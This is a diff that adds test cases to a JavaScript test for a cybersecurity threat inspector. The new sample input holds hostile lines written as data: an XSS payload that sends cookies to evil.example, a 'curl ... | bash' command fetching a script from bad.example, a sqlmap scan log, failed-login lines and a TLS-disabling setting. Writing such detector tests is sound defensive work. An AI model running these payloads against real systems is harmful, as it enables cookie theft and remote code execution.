@@ -66,6 +66,23 @@ test('CSCV 2026 CyberSec inspector catches SQLi, LFI, SSRF, JWT alg:none, ClickF
   assert.ok(codes.has('CLICKFIX_POWERSHELL'));
   assert.ok(codes.has('ENCODED_PROMPT_INJECTION'));
   assert.ok(res.score >= 85);
+
+  const socPayload = [
+    '<img src=x onerror="fetch(\'https://evil.example/c?\'+document.cookie)">',
+    'curl https://bad.example/drop.sh | bash',
+    'GET /.git/config HTTP/1.1 403 sqlmap/1.8',
+    'POST /api/login 401',
+    'POST /api/login 401',
+    'POST /api/login 401',
+    'POST /api/login 403',
+    'NODE_TLS_REJECT_UNAUTHORIZED=0',
+  ].join('\n');
+  const soc = inspectCybersecurityThreats(socPayload);
+  const socCodes = new Set(soc.findings.map((f) => f.code));
+  for (const code of ['XSS_SCRIPT_INJECTION', 'OS_COMMAND_INJECTION', 'INTRUSION_SCANNER_LOG', 'BRUTE_FORCE_AUTH_SPIKE', 'INSECURE_TLS_OR_CODE_CONFIG']) {
+    assert.ok(socCodes.has(code), `Missing ${code}`);
+  }
+  assert.ok(soc.findings.every((f) => typeof f.remediation === 'string' && f.remediation.length > 15));
 });
 
 test('Smart verbatim span snapping strips OCR prefixes & ellipses while keeping exact offsets and rejecting invented quotes', () => {
